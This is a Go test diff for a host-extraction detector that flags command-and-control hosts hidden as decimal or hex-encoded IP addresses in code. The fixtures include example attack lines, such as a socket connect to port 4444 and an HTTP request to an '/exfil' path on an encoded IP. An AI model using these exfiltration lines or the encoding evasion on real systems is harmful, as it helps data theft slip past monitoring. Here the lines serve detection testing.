@@ -142,3 +142,56 @@ func TestExtractHostsNoMethodNameFalsePositive(t *testing.T) {
 		t.Fatalf("real C2 host missing: %v", got)
 	}
 }
+
+func TestExtractHostsEncodedIPBypass(t *testing.T) {
+	// 172097812 = 0x0A420114 = 10.66.1.20
+	cases := []struct {
+		code string
+		want string
+	}{
+		{`s.connect(("172097812", 4444))`, "10.66.1.20"},
+		{`socket.gethostbyaddr("0x0A420114")`, "10.66.1.20"},
+		{`requests.get("http://172097812/exfil")`, "10.66.1.20"},
+		{`urlopen("http://0x0A420114:8080/")`, "10.66.1.20"},
+	}
+	for _, c := range cases {
+		got := ExtractHosts(c.code)
+		found := false
+		for _, h := range got {
+			if h == c.want {
+				found = true
+			}
+		}
+		if !found {
+			t.Fatalf("ExtractHosts(%q) = %v, missing encoded IP %q", c.code, got, c.want)
+		}
+	}
+}
+
+func TestExtractHostsNoNumericFalsePositive(t *testing.T) {
+	// Bare timestamps/counters outside a network-call context must NOT be
+	// extracted (observe mode would drown in false positives otherwise).
+	for _, code := range []string{
+		`t = 1698240000; print(t)`,
+		`for i in range(12345678): pass`,
+		`PORT = 4444  # 4 digits, below 2^24 anyway`,
+	} {
+		if got := ExtractHosts(code); len(got) != 0 {
+			t.Fatalf("ExtractHosts(%q) = %v, want none", code, got)
+		}
+	}
+}
+
+func TestNormalizeEncodedIPRanges(t *testing.T) {
+	if got := normalizeEncodedIP("16777216"); got != "1.0.0.0" { // 2^24 lower bound
+		t.Fatalf("lower bound: got %q", got)
+	}
+	if got := normalizeEncodedIP("4294967295"); got != "255.255.255.255" { // 2^32-1
+		t.Fatalf("upper bound: got %q", got)
+	}
+	for _, bad := range []string{"16777215", "4294967296", "12345678901", "0x123", "12ab", ""} {
+		if got := normalizeEncodedIP(bad); got != "" {
+			t.Fatalf("normalizeEncodedIP(%q) = %q, want empty", bad, got)
+		}
+	}
+}
